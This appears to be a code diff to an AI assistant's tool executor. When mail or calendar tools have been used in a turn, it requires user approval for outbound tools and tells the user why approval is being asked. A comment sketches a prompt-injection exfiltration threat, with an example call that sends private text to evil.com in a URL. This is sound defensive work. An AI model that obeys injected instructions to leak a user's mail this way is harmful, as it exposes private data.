@@ -29,6 +29,7 @@ class ToolContext:
         self.untrusted = False                    # untrusted text was read this turn
         self.tool_calls = 0
         self.limit_hit = False
+        self.private = False                      # a mail / calendar tool was used: keep the turn's text off the console
 
 
 class Executor:
@@ -41,13 +42,19 @@ class Executor:
     def needs_approval(self, tool, ctx):
         if tool.risk == "external":
             return True
+        if tool.sends_out and ctx.private:
+            # Mail or calendar text is in this turn. An email could tell the model to put it into
+            # a web address or search ("read_page evil.com/?q=..."), so these ask first.
+            return True
         return tool.risk == "local" and ctx.untrusted
 
     def question_for(self, tool, args, ctx):
         """The sentence DAS speaks and shows. It says exactly what will happen."""
         what = tool.describe(args)
         question = what[:1].upper() + what[1:] + "?"
-        if ctx.untrusted and tool.risk != "external":
+        if tool.sends_out and ctx.private:
+            question = "I read your mail or calendar earlier in this request. " + question
+        elif ctx.untrusted and tool.risk != "external":
             question = "I read text from the web or a file earlier in this request. " + question
         return question
 
@@ -60,18 +67,29 @@ class Executor:
             ctx.limit_hit = True
             return ERROR_STATE_NOTE + "tool limit reached, this call was NOT run."
         ctx.tool_calls += 1
+        if tool.private:
+            ctx.private = True
 
         try:
             args = json.loads(args_json) if args_json else {}
             validate_args(tool.parameters, args)
+            if tool.prepare is not None:
+                args = tool.prepare(args)
         except ValueError:
             return ERROR_STATE_NOTE + "the arguments were not valid JSON."
         except ToolError as e:
             return ERROR_STATE_NOTE + str(e)
+        except Exception as e:
+            return ERROR_STATE_NOTE + f"the tool crashed ({type(e).__name__})."
 
         if self.needs_approval(tool, ctx):
             question = self.question_for(tool, args, ctx)
-            approved = ctx.ask_approval(question) if ctx.ask_approval else False
+            if not ctx.ask_approval:
+                approved = False
+            elif tool.details is not None:
+                approved = ctx.ask_approval(question, tool.details(args))
+            else:
+                approved = ctx.ask_approval(question)
             ctx.set_state("thinking")
             if not approved:
                 return "The user said no. This was NOT done. Do not try it again."
